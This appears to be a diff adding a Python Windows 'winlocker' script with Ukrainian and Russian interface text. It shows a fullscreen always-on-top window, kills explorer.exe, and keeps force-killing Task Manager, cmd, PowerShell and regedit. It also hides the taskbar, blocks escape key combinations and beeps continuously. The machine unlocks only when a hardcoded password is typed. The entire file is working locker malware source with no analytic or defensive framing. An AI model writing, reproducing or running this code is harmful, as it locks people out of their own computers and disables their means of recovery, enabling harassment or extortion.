@@ -1,0 +1,170 @@
+# python, win_locker.py, win10/11
+import ctypes, os, subprocess, sys, time, threading, base64, io
+import win32con, win32gui, win32api
+import keyboard
+from PIL import Image
+
+PASSWORD = "NIGEI"
+KILL_EXPLORER = True
+HIDE_TASKBAR = True
+
+def is_admin():
+    try:
+        return ctypes.windll.shell32.IsUserAnAdmin()
+    except Exception:
+        return False
+
+def beep():
+    try:
+        win32api.Beep(3000, 150)
+    except Exception:
+        pass
+
+def beep_loop():
+    def run():
+        while True:
+            beep()
+            time.sleep(0.45)
+    threading.Thread(target=run, daemon=True).start()
+
+def kill_bad_guys():
+    for name in ("taskmgr.exe", "cmd.exe", "powershell.exe", "regedit.exe",
+                 "taskkill.exe", "mmc.exe", "wscript.exe", "cscript.exe"):
+        subprocess.call(["taskkill", "/f", "/im", name],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+def hide_taskbar():
+    for cls in ("Shell_TrayWnd", "Shell_SecondaryTrayWnd"):
+        hwnd = win32gui.FindWindow(cls, None)
+        if hwnd:
+            win32gui.ShowWindow(hwnd, win32con.SW_HIDE)
+
+def block_keys():
+    for combo in ("windows", "left windows", "right windows",
+                  "alt+tab", "alt+esc", "alt+f4", "ctrl+esc", "ctrl+shift+esc"):
+        try:
+            if "+" in combo:
+                keyboard.add_hotkey(combo, lambda: None, suppress=True)
+            else:
+                keyboard.block_key(combo)
+        except Exception:
+            pass
+
+def load_b64(path):
+    with open(path, "rb") as f:
+        return base64.b64encode(f.read()).decode("utf-8")
+
+IMGS = [load_b64(p) for p in ("1.jpg", "2.jpg", "3.jpg")]
+
+class Locker:
+    def __init__(self):
+        self.hwnd = None
+        self.edit = None
+        self.btn = None
+        self.pic = None
+
+    def register(self):
+        wc = win32gui.WNDCLASS()
+        wc.lpfnWndProc = self.wnd_proc
+        wc.lpszClassName = "WinLockerWnd"
+        wc.hInstance = win32api.GetModuleHandle(None)
+        wc.hbrBackground = win32con.COLOR_BLACK
+        try:
+            win32gui.RegisterClass(wc)
+        except Exception:
+            pass
+
+    def create(self):
+        self.register()
+        self.hwnd = win32gui.CreateWindowEx(
+            win32con.WS_EX_TOPMOST | win32con.WS_EX_TOOLWINDOW,
+            "WinLockerWnd", "OSINT Academy",
+            win32con.WS_POPUP | win32con.WS_VISIBLE,
+            0, 0, win32api.GetSystemMetrics(0), win32api.GetSystemMetrics(1),
+            0, 0, win32api.GetModuleHandle(None), None)
+        win32gui.ShowWindow(self.hwnd, win32con.SW_SHOW)
+        self.build()
+        self.show_stage(0)
+        return self.hwnd
+
+    def build(self):
+        w, h = win32api.GetSystemMetrics(0), win32api.GetSystemMetrics(1)
+        self.pic = win32gui.CreateWindow("STATIC", "",
+            win32con.WS_CHILD | win32con.WS_VISIBLE | win32con.SS_BITMAP | win32con.SS_CENTER,
+            0, 0, w, h, self.hwnd, 0, win32api.GetModuleHandle(None), None)
+
+    def show_stage(self, idx):
+        if idx >= len(IMGS):
+            self.show_input()
+            return
+        data = base64.b64decode(IMGS[idx])
+        im = Image.open(io.BytesIO(data))
+        im = im.resize((win32api.GetSystemMetrics(0), win32api.GetSystemMetrics(1)), Image.Resampling.LANCZOS)
+        im.save("_stage.bmp")
+        hbmp = win32gui.LoadImage(None, "_stage.bmp", win32con.IMAGE_BITMAP, 0, 0,
+                                  win32con.LR_LOADFROMFILE | win32con.LR_CREATEDIBSECTION)
+        win32gui.SendMessage(self.pic, win32con.STM_SETIMAGE, win32con.IMAGE_BITMAP, hbmp)
+
+        def next_stage():
+            time.sleep(3)
+            self.show_stage(idx + 1)
+        threading.Thread(target=next_stage, daemon=True).start()
+
+    def show_input(self):
+        w, h = win32api.GetSystemMetrics(0), win32api.GetSystemMetrics(1)
+        self.edit = win32gui.CreateWindowEx(
+            win32con.WS_EX_CLIENTEDGE, "EDIT", "",
+            win32con.WS_CHILD | win32con.WS_VISIBLE | win32con.ES_CENTER,
+            w // 2 - 150, h - 100, 300, 30,
+            self.hwnd, 1001, win32api.GetModuleHandle(None), None)
+        self.btn = win32gui.CreateWindow(
+            "BUTTON", "Далі [Enter]",
+            win32con.WS_CHILD | win32con.WS_VISIBLE | win32con.BS_DEFPUSHBUTTON,
+            w // 2 + 160, h - 100, 120, 30,
+            self.hwnd, 1002, win32api.GetModuleHandle(None), None)
+
+    def check(self):
+        if not self.edit:
+            return
+        if win32gui.GetWindowText(self.edit) == PASSWORD:
+            win32gui.DestroyWindow(self.hwnd)
+            self.hwnd = None
+            subprocess.call(["explorer.exe"])
+        else:
+            win32gui.SetWindowText(self.edit, "")
+            win32gui.MessageBox(self.hwnd, "Неверный код", "Ошибка", win32con.MB_OK)
+
+    def wnd_proc(self, hwnd, msg, wp, lp):
+        if msg == win32con.WM_CLOSE:
+            return 0
+        if msg == win32con.WM_COMMAND and lp == self.btn:
+            self.check()
+            return 0
+        if msg == win32con.WM_KEYDOWN and wp == win32con.VK_RETURN:
+            self.check()
+            return 0
+        return win32gui.DefWindowProc(hwnd, msg, wp, lp)
+
+def main():
+    if not is_admin():
+        print("Запусти от имени администратора")
+        return
+    if KILL_EXPLORER:
+        subprocess.call(["taskkill", "/f", "/im", "explorer.exe"],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    lock = Locker()
+    lock.create()
+    beep_loop()
+    block_keys()
+    running = True
+    while running:
+        kill_bad_guys()
+        if HIDE_TASKBAR:
+            hide_taskbar()
+        win32gui.PumpWaitingMessages()
+        if lock.hwnd is None:
+            running = False
+        time.sleep(0.05)
+
+if __name__ == "__main__":
+    main()
